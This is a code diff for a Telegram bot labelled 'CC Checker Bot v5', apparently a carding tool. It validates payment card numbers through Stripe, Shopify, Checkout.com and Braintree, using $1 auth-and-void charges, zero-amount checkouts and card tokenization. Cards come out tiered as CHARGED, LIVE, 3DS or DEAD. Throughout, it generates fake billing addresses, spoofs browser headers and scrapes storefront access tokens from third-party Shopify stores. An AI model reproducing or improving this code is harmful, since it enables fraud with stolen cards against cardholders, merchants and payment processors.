+        "card[exp_year]":    "20" + card["year"],
+        "card[cvc]":         card["cvv"],
+        "billing_details[name]": "John Doe",
+    }
+    try:
+        async with session.post(
+            "https://api.stripe.com/v1/payment_methods",
+            data=pm_data, headers=headers,
+            timeout=aiohttp.ClientTimeout(total=10),
+        ) as r:
+            resp = await r.json()
+            if r.status == 200 and resp.get("id"):
+                # Read 3DS support from PM card object
+                card_obj  = resp.get("card",{}) or {}
+                tds_usage = card_obj.get("three_d_secure_usage",{}) or {}
+                supported = tds_usage.get("supported", False)
+                tds_label = "🔵 3DS Supported" if supported else "🟢 No 3DS"
+                detail = parse_stripe_3ds(resp)  # PM response — will hit Path C
+                if not detail["is_3ds"] and supported:
+                    detail = {
+                        "is_3ds":True,"ds_version":"supported","flow":"pm_flag",
+                        "label":tds_label,"acs_url":None,"ds2_detail":None,"raw_action":None,
+                    }
+                return {
+                    "tier":       "LIVE",
+                    "msg":        f"Tokenized ✅ | {tds_label}",
+                    "gateway":    "Stripe PK",
+                    "3ds_detail": detail,
+                }
+            err  = resp.get("error",{})
             code = err.get("code","")
             msg  = err.get("message","unknown")[:60]
             if code in STRIPE_LIVE_CODES:
-                return {"tier": "LIVE",    "msg": msg, "gateway": "Stripe SK"}
+                return {"tier":"LIVE","msg":msg,"gateway":"Stripe PK","3ds_detail":None}
             if code in STRIPE_DEAD_CODES:
-                return {"tier": "DEAD",    "msg": msg, "gateway": "Stripe SK"}
-            return {"tier": "UNKNOWN", "msg": f"status={status} {msg}", "gateway": "Stripe SK"}
+                return {"tier":"DEAD","msg":msg,"gateway":"Stripe PK","3ds_detail":None}
+            return {"tier":"UNKNOWN","msg":msg,"gateway":"Stripe PK","3ds_detail":None}
     except asyncio.TimeoutError:
-        return {"tier": "UNKNOWN", "msg": "Timeout", "gateway": "Stripe SK"}
+        return {"tier":"UNKNOWN","msg":"Timeout","gateway":"Stripe PK","3ds_detail":None}
     except Exception as e:
-        return {"tier": "UNKNOWN", "msg": str(e)[:40], "gateway": "Stripe SK"}
+        return {"tier":"UNKNOWN","msg":str(e)[:40],"gateway":"Stripe PK","3ds_detail":None}
 
-# ─── Shopify Checker ──────────────────────────────────────────────
-async def gw_shopify(session: aiohttp.ClientSession, card: dict) -> dict:
+# ═══════════════════════════════════════════════════════════════════
+# SHOPIFY — VAULT + CHECKOUT (FIXED)
+# ═══════════════════════════════════════════════════════════════════
+SHOPIFYCS_VAULT_URL = "https://elb.deposit.shopifycs.com/sessions"
+
+async def _vault_card_shopify(
+    session: aiohttp.ClientSession,
+    card:    dict,
+    addr:    dict,
+) -> str | None:
     """
-    Uses Shopify Storefront API to attempt a card tokenization.
-    Requires shopify_token (storefront access token) + myshopify domain.
-    Falls back to scraping a Shopify store from SHOPIFY_STORES list.
+    Real Shopify card vault via shopifycs.com.
+    Returns vault session_id on success.
     """
-    token  = cached_keys.get("shopify_token")
-    domain = cached_keys.get("shopify_domain")  # e.g. "store.myshopify.com"
-
-    # auto-discover if not cached
-    if not token or not domain:
-        result = await _discover_shopify(session)
-        if not result:
-            return {"tier": "NO_KEY", "msg": "No Shopify token found", "gateway": "Shopify"}
-        token, domain = result
-        cached_keys["shopify_token"]  = token
-        cached_keys["shopify_domain"] = domain
-
-    # Shopify Storefront API — card tokenization via checkout
-    endpoint = f"https://{domain}/api/2023-10/graphql.json"
-    headers  = {
-        "X-Shopify-Storefront-Access-Token": token,
-        "Content-Type": "application/json",
+    payload = {
+        "credit_card": {
+            "number":             card["card"],
+            "first_name":         addr["name"].split()[0],
+            "last_name":          addr["name"].split()[-1],
+            "month":              int(card["month"]),
+            "year":               int("20" + card["year"]),
+            "verification_value": card["cvv"],
+        }
     }
-    # Step 1 — create checkout
-    create_query = """
-    mutation {
-      checkoutCreate(input: {
-        lineItems: [],
-        email: "test@example.com"
-      }) {
-        checkout { id webUrl }
-        checkoutUserErrors { code field message }
-      }
-    }
-    """
     try:
         async with session.post(
-            endpoint, json={"query": create_query}, headers=headers,
+            SHOPIFYCS_VAULT_URL,
+            json=payload,
+            headers={
+                "Content-Type": "application/json",
+                "User-Agent":   "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/124.0",
+                "Accept":       "application/json",
+                "Origin":       "https://checkout.shopify.com",
+                "Referer":      "https://checkout.shopify.com/",
+            },
             timeout=aiohttp.ClientTimeout(total=10),
         ) as r:
-            resp    = await r.json()
-            errors  = (resp.get("data",{}).get("checkoutCreate",{}) or {}).get("checkoutUserErrors",[])
-            checkout = (resp.get("data",{}).get("checkoutCreate",{}) or {}).get("checkout")
-            if errors or not checkout:
-                err_msg = errors[0]["message"] if errors else "No checkout created"
-                return {"tier": "UNKNOWN", "msg": err_msg[:60], "gateway": "Shopify"}
-            checkout_id = checkout["id"]
-
-        # Step 2 — apply credit card payment
-        addr = fake_address("US")
-        payment_query = f"""
-        mutation {{
-          checkoutCompleteWithCreditCardV2(
-            checkoutId: "{checkout_id}"
-            payment: {{
-              paymentAmount: {{ amount: "0.00", currencyCode: USD }}
-              idempotencyKey: "{checkout_id}"
-              billingAddress: {{
-                firstName: "{addr['name'].split()[0]}"
-                lastName:  "{addr['name'].split()[-1]}"
-                address1:  "{addr['address']}"
-                city:      "{addr['city']}"
-                province:  "{addr['state']}"
-                country:   "US"
-                zip:       "{addr['zip']}"
-              }}
-              creditCardNumber: "{card['card']}"
-              sessionId: "stub"
-              vaultId:   "stub"
-            }}
-          ) {{
-            payment {{ id ready errorMessage }}
-            checkoutUserErrors {{ code field message }}
-          }}
-        }}
-        """
-        async with session.post(
-            endpoint, json={"query": payment_query}, headers=headers,
-            timeout=aiohttp.ClientTimeout(total=10),
-        ) as r:
-            resp   = await r.json()
-            result = (resp.get("data",{}).get("checkoutCompleteWithCreditCardV2",{}) or {})
-            errs   = result.get("checkoutUserErrors",[])
-            pay    = result.get("payment",{}) or {}
-
-            if pay.get("ready"):
-                return {"tier": "CHARGED", "msg": "Shopify Checkout ✅", "gateway": "Shopify"}
-
-            err_msg = pay.get("errorMessage","")
-            if errs:
-                err_msg = errs[0].get("message","unknown")
-
-            err_lower = err_msg.lower()
-            if any(x in err_lower for x in ["declined","insufficient","do not honor"]):
-                return {"tier": "LIVE",    "msg": err_msg[:60], "gateway": "Shopify"}
-            if any(x in err_lower for x in ["invalid","expired","number","cvc"]):
-                return {"tier": "DEAD",    "msg": err_msg[:60], "gateway": "Shopify"}
-            if "3d" in err_lower or "authentication" in err_lower:
-                return {"tier": "REQUIRES_3DS", "msg": err_msg[:60], "gateway": "Shopify"}
-            return {"tier": "UNKNOWN", "msg": (err_msg or "No clear result")[:60], "gateway": "Shopify"}
-    except asyncio.TimeoutError:
-        return {"tier": "UNKNOWN", "msg": "Timeout", "gateway": "Shopify"}
-    except Exception as e:
-        return {"tier": "UNKNOWN", "msg": str(e)[:40], "gateway": "Shopify"}
+            if r.status == 200:
+                data = await r.json()
+                return data.get("id")
+    except Exception:
+        pass
+    return None
 
 async def _discover_shopify(session: aiohttp.ClientSession) -> tuple[str,str] | None:
-    """Scrape SHOPIFY_STORES list to find a valid storefront token + domain."""
     headers = {"User-Agent": "Mozilla/5.0"}
     for store_url in SHOPIFY_STORES:
         try:
-            # check /meta.json for Shopify confirmation
             async with session.get(
                 f"{store_url}/meta.json", headers=headers,
                 timeout=aiohttp.ClientTimeout(total=6),
             ) as r:
                 if r.status != 200:
                     continue
-                meta = await r.json()
-                # extract myshopify domain
+                meta   = await r.json()
                 domain = meta.get("myshopify_domain","")
                 if not domain:
                     continue
-
-            # check JS bundle for storefront token
             async with session.get(
-                store_url, headers=headers,
-                timeout=aiohttp.ClientTimeout(total=8),
+                store_url, headers=headers, timeout=aiohttp.ClientTimeout(total=8),
             ) as r:
                 if r.status != 200:
                     continue
@@ -655,16 +979,366 @@ async def _discover_shopify(session: aiohttp.ClientSession) -> tuple[str,str] | 
             continue
     return None
 
-# ─── Braintree ────────────────────────────────────────────────────
+async def gw_shopify(session: aiohttp.ClientSession, card: dict) -> dict:
+    global cached_keys
+    token  = cached_keys.get("shopify_token")
+    domain = cached_keys.get("shopify_domain")
+
+    if not token or not domain:
+        result = await _discover_shopify(session)
+        if not result:
+            return {"tier":"NO_KEY","msg":"No Shopify token found","gateway":"Shopify","3ds_detail":None}
+        token, domain = result
+        cached_keys["shopify_token"]  = token
+        cached_keys["shopify_domain"] = domain
+
+    endpoint = f"https://{domain}/api/2023-10/graphql.json"
+    gql_headers = {
+        "X-Shopify-Storefront-Access-Token": token,
+        "Content-Type": "application/json",
+        "User-Agent":   "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/124.0",
+    }
+    addr = fake_address("US")
+
+    # Step 1 — vault card at shopifycs.com (real session_id)
+    vault_id = await _vault_card_shopify(session, card, addr)
+    if not vault_id:
+        return {"tier":"UNKNOWN","msg":"shopifycs vault failed","gateway":"Shopify","3ds_detail":None}
+
+    # Step 2 — create checkout
+    fn, ln = addr["name"].split()[0], addr["name"].split()[-1]
+    create_q = f"""
+    mutation {{
+      checkoutCreate(input: {{
+        lineItems: [],
+        email: "test@{fn.lower()}{random.randint(100,999)}.com",
+        shippingAddress: {{
+          firstName: "{fn}", lastName: "{ln}",
+          address1: "{addr['address']}", city: "{addr['city']}",
+          province: "{addr['state']}", country: "US", zip: "{addr['zip']}"
+        }}
+      }}) {{
+        checkout {{ id webUrl totalPriceV2 {{ amount currencyCode }} }}
+        checkoutUserErrors {{ code field message }}
+      }}
+    }}
+    """
+    try:
+        async with session.post(
+            endpoint, json={"query": create_q}, headers=gql_headers,
+            timeout=aiohttp.ClientTimeout(total=10),
+        ) as r:
+            resp    = await r.json()
+            co_data = (resp.get("data",{}).get("checkoutCreate",{}) or {})
+            errors  = co_data.get("checkoutUserErrors",[])
+            checkout = co_data.get("checkout")
+            if errors or not checkout:
+                err_msg = errors[0]["message"] if errors else "No checkout object"
+                return {"tier":"UNKNOWN","msg":err_msg[:60],"gateway":"Shopify","3ds_detail":None}
+            checkout_id = checkout["id"]
+
+        # Step 3 — complete with real vault_id
+        idem = str(uuid.uuid4())
+        pay_q = f"""
+        mutation {{
+          checkoutCompleteWithCreditCardV2(
+            checkoutId: "{checkout_id}"
+            payment: {{
+              paymentAmountV2: {{ amount: "0.00", currencyCode: USD }}
+              idempotencyKey: "{idem}"
+              billingAddress: {{
+                firstName: "{fn}", lastName: "{ln}",
+                address1: "{addr['address']}", city: "{addr['city']}",
+                province: "{addr['state']}", country: "US", zip: "{addr['zip']}"
+              }}
+              vaultId: "{vault_id}"
+            }}
+          ) {{
+            payment {{ id ready errorMessage checkout {{ id }} }}
+            checkoutUserErrors {{ code field message }}
+          }}
+        }}
+        """
+        async with session.post(
+            endpoint, json={"query": pay_q}, headers=gql_headers,
+            timeout=aiohttp.ClientTimeout(total=12),
+        ) as r:
+            resp   = await r.json()
+            result = (resp.get("data",{}).get("checkoutCompleteWithCreditCardV2",{}) or {})
+            errs   = result.get("checkoutUserErrors",[])
+            pay    = result.get("payment",{}) or {}
+
+            if pay.get("ready"):
+                return {"tier":"CHARGED","msg":"Shopify Checkout ✅","gateway":"Shopify","3ds_detail":None}
+
+            err_msg = pay.get("errorMessage","") or ""
+            if errs:
+                err_msg = errs[0].get("message","unknown")
+
+            # Step 4 — poll payment.ready (3 attempts, 1s apart)
+            pay_id = pay.get("id","")
+            if pay_id and not err_msg:
+                poll_q = '{ node(id: "%s") { ... on Payment { ready errorMessage } } }' % pay_id
+                for _ in range(3):
+                    await asyncio.sleep(1)
+                    try:
+                        async with session.post(
+                            endpoint, json={"query": poll_q}, headers=gql_headers,
+                            timeout=aiohttp.ClientTimeout(total=5),
+                        ) as pr:
+                            pd   = await pr.json()
+                            node = (pd.get("data",{}).get("node",{}) or {})
+                            if node.get("ready"):
+                                return {"tier":"CHARGED","msg":"Shopify Checkout ✅","gateway":"Shopify","3ds_detail":None}
+                            err_msg = node.get("errorMessage","") or err_msg
+                            if err_msg:
+                                break
+                    except Exception:
+                        break
+
+            # Classify
+            el = err_msg.lower()
+            if any(x in el for x in ["3d","authentication required","challenge","secure","3ds","enrollment"]):
+                d = {"is_3ds":True,"ds_version":"3DS","flow":"shopify_3ds",
+                     "label":"🔵 Shopify 3DS Challenge","acs_url":None,"ds2_detail":None,"raw_action":None}
+                return {"tier":"REQUIRES_3DS","msg":err_msg[:60],"gateway":"Shopify","3ds_detail":d}
+            if any(x in el for x in ["declined","insufficient","do not honor","not honored","restricted"]):
+                return {"tier":"LIVE","msg":err_msg[:60],"gateway":"Shopify","3ds_detail":None}
+            if any(x in el for x in ["invalid","expired","number","cvc","cvv","security code","wrong"]):
+                return {"tier":"DEAD","msg":err_msg[:60],"gateway":"Shopify","3ds_detail":None}
+
+            return {"tier":"UNKNOWN","msg":(err_msg or "No clear result")[:60],"gateway":"Shopify","3ds_detail":None}
+
+    except asyncio.TimeoutError:
+        return {"tier":"UNKNOWN","msg":"Timeout","gateway":"Shopify","3ds_detail":None}
+    except Exception as e:
+        return {"tier":"UNKNOWN","msg":str(e)[:40],"gateway":"Shopify","3ds_detail":None}
+
+# ═══════════════════════════════════════════════════════════════════
+# CHAOS AUTH — CHECKOUT.COM GATEWAY
+# ═══════════════════════════════════════════════════════════════════
+# Checkout.com API — full auth flow with 3DS detection
+# pk_ = public key (tokenize only)
+# sk_ = secret key (charge/auth)
+CKO_API_BASE    = "https://api.checkout.com"
+CKO_SANDBOX_BASE = "https://api.sandbox.checkout.com"
+
+async def _cko_tokenize(
+    session: aiohttp.ClientSession,
+    card:    dict,
+    pk:      str,
+) -> dict:
+    """
+    Checkout.com token creation using public key.
+    Returns token string on success.
+    """
+    headers = {
+        "Authorization": f"Bearer {pk}",
+        "Content-Type":  "application/json",
+    }
+    payload = {
+        "type":         "card",
+        "number":       card["card"],
+        "expiry_month": int(card["month"]),
+        "expiry_year":  int("20" + card["year"]),
+        "cvv":          card["cvv"],
+    }
+    base = CKO_SANDBOX_BASE if "test" in pk else CKO_API_BASE
+    try:
+        async with session.post(
+            f"{base}/tokens",
+            json=payload, headers=headers,
+            timeout=aiohttp.ClientTimeout(total=10),
+        ) as r:
+            body = await r.json()
+            return {"status": r.status, "body": body, "token": body.get("token")}
+    except Exception as e:
+        return {"status": 0, "body": {}, "token": None, "error": str(e)}
+
+async def gw_chaos(session: aiohttp.ClientSession, card: dict) -> dict:
+    """
+    Chaos Auth = Checkout.com full auth pipeline:
+    1. Tokenize card via /tokens (pk)
+    2. Create payment via /payments (sk) — $1 USD, auth-only
+    3. Parse 3DS signal from payment response (_links.redirect or requires_action)
+    4. Void auth immediately if approved
+    """
+    sk = cached_keys.get("chaos_sk")
+    pk = cached_keys.get("chaos_pk")
+
+    if not sk and not pk:
+        return {"tier":"NO_KEY","msg":"No Chaos/CKO key","gateway":"Chaos Auth","3ds_detail":None}
+
+    addr = fake_address("US")
+
+    # ── Step 1: Tokenize (pk) ─────────────────────────────────────
+    cko_token = None
+    if pk:
+        tok_result = await _cko_tokenize(session, card, pk)
+        cko_token  = tok_result.get("token")
+
+    if not sk:
+        # pk-only: return tokenize result
+        if cko_token:
+            return {
+                "tier":    "LIVE",
+                "msg":     f"Tokenized ✅ | tok={cko_token[:20]}...",
+                "gateway": "Chaos Auth (PK)",
+                "3ds_detail": None,
+            }
+        return {"tier":"DEAD","msg":"Tokenize failed","gateway":"Chaos Auth (PK)","3ds_detail":None}
+
+    # ── Step 2: Create payment (sk) ───────────────────────────────
+    base = CKO_SANDBOX_BASE if "test" in sk else CKO_API_BASE
+    headers = {
+        "Authorization": f"Bearer {sk}",
+        "Content-Type":  "application/json",
+    }
+
+    # Build source — prefer token, fallback to raw card
+    if cko_token:
+        source = {"type": "token", "token": cko_token}
+    else:
+        source = {
+            "type":         "card",
+            "number":       card["card"],
+            "expiry_month": int(card["month"]),
+            "expiry_year":  int("20" + card["year"]),
+            "cvv":          card["cvv"],
+            "name":         addr["name"],
+            "billing_address": {
+                "address_line1": addr["address"],
+                "city":          addr["city"],
+                "state":         addr["state"],
+                "zip":           addr["zip"],
+                "country":       "US",
+            },
+        }
+
+    pay_payload = {
+        "source":               source,
+        "amount":               100,            # $1.00 USD (in cents)
+        "currency":             "USD",
+        "capture":              False,          # auth-only, don't capture
+        "reference":            str(uuid.uuid4())[:8],
+        "description":          "Order",
+        "3ds":                  {"enabled": True},   # request 3DS check
+        "success_url":          "https://example.com/success",
+        "failure_url":          "https://example.com/failure",
+        "customer": {
+            "email": f"{addr['name'].replace(' ','').lower()}@example.com",
+            "name":  addr["name"],
+        },
+        "billing_descriptor": {"name": "STORE", "city": addr["city"]},
+    }
+
+    try:
+        async with session.post(
+            f"{base}/payments",
+            json=pay_payload, headers=headers,
+            timeout=aiohttp.ClientTimeout(total=15),
+        ) as r:
+            body    = await r.json()
+            status  = body.get("status","")           # Authorized, Pending, Declined
+            links   = body.get("_links",{}) or {}
+            pay_id  = body.get("id","")
+
+            # ── 3DS triggered ─────────────────────────────────────
+            # CKO returns status=Pending + _links.redirect for 3DS
+            if status == "Pending" and "redirect" in links:
+                redirect_url = (links.get("redirect",{}) or {}).get("href","")
+                # Try to detect 3DS version from URL hint
+                ver = "3DS2" if "3ds2" in redirect_url.lower() else "3DS1"
+                d = {
+                    "is_3ds":     True,
+                    "ds_version": ver,
+                    "flow":       "redirect",
+                    "label":      f"🔵 Chaos {ver} Redirect",
+                    "acs_url":    redirect_url,
+                    "ds2_detail": None,
+                    "raw_action": links,
+                }
+                return {
+                    "tier":       "REQUIRES_3DS",
+                    "msg":        f"🔵 {ver} | {redirect_url[:40]}...",
+                    "gateway":    "Chaos Auth",
+                    "3ds_detail": d,
+                }
+
+            # ── Authorized ────────────────────────────────────────
+            if status == "Authorized":
+                # Void immediately
+                if pay_id:
+                    try:
+                        await session.post(
+                            f"{base}/payments/{pay_id}/voids",
+                            json={"reference": "void"},
+                            headers=headers,
+                            timeout=aiohttp.ClientTimeout(total=5),
+                        )
+                    except Exception:
+                        pass
+                return {
+                    "tier":       "CHARGED",
+                    "msg":        "Chaos Auth ✅ (voided)",
+                    "gateway":    "Chaos Auth",
+                    "3ds_detail": None,
+                }
+
+            if status == "Card Verified":
+                return {"tier":"LIVE","msg":"Card Verified ✅","gateway":"Chaos Auth","3ds_detail":None}
+
+            # ── Declined ─────────────────────────────────────────
+            if status == "Declined":
+                resp_code = body.get("response_code","")
+                resp_summary = body.get("response_summary","unknown")[:60]
+
+                # CKO 3DS decline codes
+                # 20154 = Card declined due to 3DS Auth Required
+                # 20153 = 3DS authentication required by issuer
+                if resp_code in ("20154","20153","20055"):
+                    d = {
+                        "is_3ds":True,"ds_version":"issuer","flow":"issuer_decline",
+                        "label":f"🔵 Issuer 3DS ({resp_code})","acs_url":None,
+                        "ds2_detail":None,"raw_action":None,
+                    }
+                    return {"tier":"REQUIRES_3DS","msg":f"🔵 Issuer 3DS ({resp_summary})","gateway":"Chaos Auth","3ds_detail":d}
+
+                # Live decline codes (card valid, bank declined for other reasons)
+                # 20005=Do not honor, 20051=Insufficient funds, 20062=Restricted card
+                live_codes = {"20005","20051","20062","20065","20091","20096","20012"}
+                dead_codes = {"20006","20014","20056","20061","20085","200N7","20006"}
+                if resp_code in live_codes:
+                    return {"tier":"LIVE","msg":resp_summary,"gateway":"Chaos Auth","3ds_detail":None}
+                if resp_code in dead_codes:
+                    return {"tier":"DEAD","msg":resp_summary,"gateway":"Chaos Auth","3ds_detail":None}
+
+                return {"tier":"UNKNOWN","msg":f"{resp_code} {resp_summary}","gateway":"Chaos Auth","3ds_detail":None}
+
+            # Fallback
+            return {"tier":"UNKNOWN","msg":f"status={status}","gateway":"Chaos Auth","3ds_detail":None}
+
+    except asyncio.TimeoutError:
+        return {"tier":"UNKNOWN","msg":"Timeout","gateway":"Chaos Auth","3ds_detail":None}
+    except Exception as e:
+        return {"tier":"UNKNOWN","msg":str(e)[:40],"gateway":"Chaos Auth","3ds_detail":None}
+
+# ═══════════════════════════════════════════════════════════════════
+# BRAINTREE
+# ═══════════════════════════════════════════════════════════════════
 async def gw_braintree(session: aiohttp.ClientSession, card: dict) -> dict:
     key = cached_keys.get("braintree")
     if not key:
-        return {"tier": "NO_KEY", "msg": "No Key", "gateway": "Braintree"}
+        return {"tier":"NO_KEY","msg":"No Key","gateway":"Braintree","3ds_detail":None}
     gql = """
     mutation TokenizeCreditCard($input: TokenizeCreditCardInput!) {
       tokenizeCreditCard(input: $input) {
         paymentMethod {
-          id details { ... on CreditCardDetails { last4 } }
+          id
+          details { ... on CreditCardDetails {
+            last4 cardType
+            threeDSecureInfo { enrolled liabilityShifted liabilityShiftPossible }
+          }}
         }
       }
     }
@@ -688,61 +1362,84 @@ async def gw_braintree(session: aiohttp.ClientSession, card: dict) -> dict:
         ) as r:
             resp = await r.json()
             if "errors" in resp:
-                msg = resp["errors"][0].get("message","unknown").lower()
-                tier = "DEAD" if any(x in msg for x in ["invalid","expired","luhn"]) else "UNKNOWN"
-                return {"tier": tier, "msg": resp["errors"][0].get("message","")[:60], "gateway": "Braintree"}
-            pm = (resp.get("data") or {}).get("tokenizeCreditCard",{}).get("paymentMethod")
+                msg  = resp["errors"][0].get("message","unknown")
+                tier = "DEAD" if any(x in msg.lower() for x in ["invalid","expired","luhn"]) else "UNKNOWN"
+                return {"tier":tier,"msg":msg[:60],"gateway":"Braintree","3ds_detail":None}
+            pm = ((resp.get("data") or {}).get("tokenizeCreditCard",{}) or {}).get("paymentMethod")
             if pm:
-                return {"tier": "LIVE", "msg": "Tokenized ✅", "gateway": "Braintree"}
-            return {"tier": "UNKNOWN", "msg": "No data", "gateway": "Braintree"}
+                details  = (pm.get("details",{}) or {})
+                tds_info = details.get("threeDSecureInfo",{}) or {}
+                enrolled = tds_info.get("enrolled", False)
+                d = None
+                if enrolled:
+                    d = {
+                        "is_3ds":True,"ds_version":"Braintree","flow":"enrolled",
+                        "label":"🔵 BT 3DS Enrolled","acs_url":None,"ds2_detail":None,"raw_action":tds_info,
+                    }
+                return {
+                    "tier":       "LIVE" if not enrolled else "REQUIRES_3DS",
+                    "msg":        f"Tokenized ✅ | {'3DS Enrolled' if enrolled else 'No 3DS'}",
+                    "gateway":    "Braintree",
+                    "3ds_detail": d,
+                }
+            return {"tier":"UNKNOWN","msg":"No data","gateway":"Braintree","3ds_detail":None}
     except asyncio.TimeoutError:
-        return {"tier": "UNKNOWN", "msg": "Timeout", "gateway": "Braintree"}
+        return {"tier":"UNKNOWN","msg":"Timeout","gateway":"Braintree","3ds_detail":None}
     except Exception as e:
-        return {"tier": "UNKNOWN", "msg": str(e)[:40], "gateway": "Braintree"}
+        return {"tier":"UNKNOWN","msg":str(e)[:40],"gateway":"Braintree","3ds_detail":None}
 
-# ─── Run All Gateways ─────────────────────────────────────────────
+# ═══════════════════════════════════════════════════════════════════
+# RUN ALL GATEWAYS
+# ═══════════════════════════════════════════════════════════════════
 GW_FUNCS = {
-    "stripe_sk":  gw_stripe_sk,   # charge attempt first (best)
-    "stripe_pk":  gw_stripe_pk,   # tokenize fallback
+    "stripe_sk":  gw_stripe_sk,
+    "stripe_pk":  gw_stripe_pk,
+    "chaos":      gw_chaos,
     "shopify":    gw_shopify,
     "braintree":  gw_braintree,
 }
 
 async def run_all_gateways(card: dict) -> dict:
-    """
-    Returns {
-        "best_tier":  str,          # highest tier across all gateways
-        "results":    [dict, ...],  # per-gateway results
-        "text":       str,          # formatted display block
-    }
-    """
     async with aiohttp.ClientSession() as session:
-        tasks   = {gw_id: GW_FUNCS[gw_id](session, card) for gw_id in GW_FUNCS}
+        # Also add Privy if session token available
+        tasks = {gw_id: GW_FUNCS[gw_id](session, card) for gw_id in GW_FUNCS}
+        if privy_token:
+            tasks["privy"] = privy_3ds_lookup(session, card, privy_token)
         results = await asyncio.gather(*tasks.values(), return_exceptions=True)
 
-    tier_rank = {"CHARGED": 5, "LIVE": 4, "REQUIRES_3DS": 3, "UNKNOWN": 2, "DEAD": 1, "NO_KEY": 0}
     best_tier = "DEAD"
     rows      = []
-
     for (gw_id, _), result in zip(tasks.items(), results):
-        if isinstance(result, Exception):
-            r = {"tier": "UNKNOWN", "msg": "Error", "gateway": gw_id}
-        else:
-            r = result
+        r = result if not isinstance(result, Exception) else \
+            {"tier":"UNKNOWN","msg":"Error","gateway":gw_id,"3ds_detail":None}
         rows.append(r)
-        if tier_rank.get(r["tier"],0) > tier_rank.get(best_tier,0):
+        if TIER_RANK.get(r["tier"],0) > TIER_RANK.get(best_tier,0):
             best_tier = r["tier"]
+
+    # 3DS consensus — if any gateway says 3DS, upgrade non-VBV LIVE to 3DS
+    any_3ds  = any(r["tier"] == "REQUIRES_3DS" for r in rows)
+    any_live = any(r["tier"] in ("LIVE","CHARGED") for r in rows)
 
     lines = ["**🌐 Gateway Results:**"]
     for r in rows:
-        icon = TIER_ICONS.get(r["tier"],"⚠️")
-        gw   = r.get("gateway", "?")
-        msg  = r.get("msg","?")
-        lines.append(f"`{gw:<14}` {icon} `{msg}`")
+        icon   = TIER_ICONS.get(r["tier"],"⚠️")
+        gw     = r.get("gateway","?")
+        msg    = r.get("msg","?")
+        d      = r.get("3ds_detail")
+        ds_tag = f" `[{d['ds_version']}]`" if d and d.get("ds_version") else ""
+        lines.append(f"`{gw:<18}` {icon}{ds_tag} `{msg}`")
 
-    return {"best_tier": best_tier, "results": rows, "text": "\n".join(lines)}
+    return {
+        "best_tier": best_tier,
+        "results":   rows,
+        "any_3ds":   any_3ds,
+        "any_live":  any_live,
+        "text":      "\n".join(lines),
+    }
 
-# ─── CC Parsing ───────────────────────────────────────────────────
+# ═══════════════════════════════════════════════════════════════════
+# CC PARSING
+# ═══════════════════════════════════════════════════════════════════
 def parse_cc_input(text: str) -> dict | None:
     parts   = re.split(r"[|\s/]+", text.strip())
     cleaned = re.sub(r"[\s\-]","", parts[0]) if parts else ""
@@ -766,9 +1463,16 @@ def parse_bulk_cc_input(text: str) -> list[dict]:
             cards.append(parsed)
     return cards
 
-# ─── Result Builder ───────────────────────────────────────────────
-def build_result(parsed: dict, luhn: bool, bin_data: dict,
-                 gw_result: dict | None = None, addr: dict | None = None) -> str:
+# ═══════════════════════════════════════════════════════════════════
+# RESULT BUILDER
+# ═══════════════════════════════════════════════════════════════════
+def build_result(
+    parsed:    dict,
+    luhn:      bool,
+    bin_data:  dict,
+    gw_result: dict | None = None,
+    addr:      dict | None = None,
+) -> str:
     card         = parsed["card"]
     b            = bin_data
     country_code = b.get("country",{}).get("alpha2","US")
@@ -778,6 +1482,18 @@ def build_result(parsed: dict, luhn: bool, bin_data: dict,
     best_tier  = gw_result["best_tier"] if gw_result else "UNKNOWN"
     tier_icon  = TIER_ICONS.get(best_tier,"⚠️")
     vbv_status = check_vbv(card, b)
+
+    # Collect 3DS details from all gateways
+    any_3ds = gw_result.get("any_3ds", False) if gw_result else False
+    ds_details = []
+    if gw_result:
+        for r in gw_result.get("results",[]):
+            d = r.get("3ds_detail")
+            if d and d.get("is_3ds"):
+                ver = d.get("ds_version","?")
+                flw = d.get("flow","")
+                gw  = r.get("gateway","?")
+                ds_details.append(f"`{gw}` → {ver} ({flw})")
 
     lines = [
         f"{tier_icon} **{best_tier}** | 💳 `{card[:6]}{'x'*(len(card)-10)}{card[-4:]}`\n",
@@ -792,6 +1508,15 @@ def build_result(parsed: dict, luhn: bool, bin_data: dict,
         f"**Country:** {b.get('country',{}).get('emoji','')} "
             f"{b.get('country',{}).get('name','?')} "
             f"({b.get('country',{}).get('currency','?')})\n",
+    ]
+
+    if ds_details:
+        lines.append("**🔵 3DS Details:**")
+        for d in ds_details:
+            lines.append(d)
+        lines.append("")
+
+    lines += [
         "**📍 Fake Billing Address:**",
         f"`Name:    {addr['name']}`",
         f"`Address: {addr['address']}`",
@@ -800,13 +1525,16 @@ def build_result(parsed: dict, luhn: bool, bin_data: dict,
         f"`Country: {addr['country']}`",
         f"`Phone:   {addr['phone']}`",
     ]
+
     if gw_result:
         lines.append("")
         lines.append(gw_result["text"])
 
     return "\n".join(lines)
 
-# ─── Keyboards ────────────────────────────────────────────────────
+# ═══════════════════════════════════════════════════════════════════
+# KEYBOARDS
+# ═══════════════════════════════════════════════════════════════════
 def main_menu() -> InlineKeyboardMarkup:
     return InlineKeyboardMarkup([
         [
@@ -819,23 +1547,32 @@ def main_menu() -> InlineKeyboardMarkup:
         ],
         [
             InlineKeyboardButton("🔄 Scrape Keys", callback_data="menu_scrape"),
-            InlineKeyboardButton("ℹ️ Help",         callback_data="menu_help"),
+            InlineKeyboardButton("🔑 Privy Setup", callback_data="menu_privy"),
+        ],
+        [
+            InlineKeyboardButton("ℹ️ Help", callback_data="menu_help"),
         ],
     ])
 
 def back_kb() -> InlineKeyboardMarkup:
     return InlineKeyboardMarkup([[InlineKeyboardButton("🔙 Back", callback_data="menu_main")]])
 
-# ─── /start ───────────────────────────────────────────────────────
+# ═══════════════════════════════════════════════════════════════════
+# /start
+# ═══════════════════════════════════════════════════════════════════
 async def start(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
+    global privy_token
     user_state.pop(update.effective_user.id, None)
+    privy_status = "✅ Active" if privy_token else "❌ Not set"
     text = (
-        "👾 *CC Checker Bot v3*\n"
+        "👾 *CC Checker Bot v5*\n"
         "━━━━━━━━━━━━━━━━━━━━━\n"
-        "💚 CHARGED — Auth/$1 success (best)\n"
+        "💚 CHARGED — Auth/$1 success\n"
         "✅ LIVE    — Tokenized, non-VBV\n"
         "🔵 3DS     — 3DS challenge triggered\n"
         "❌ DEAD    — Declined / invalid\n"
+        "━━━━━━━━━━━━━━━━━━━━━\n"
+        f"🔑 Privy: {privy_status}\n"
         "━━━━━━━━━━━━━━━━━━━━━\n"
         "Neeche se option choose karo 👇"
     )
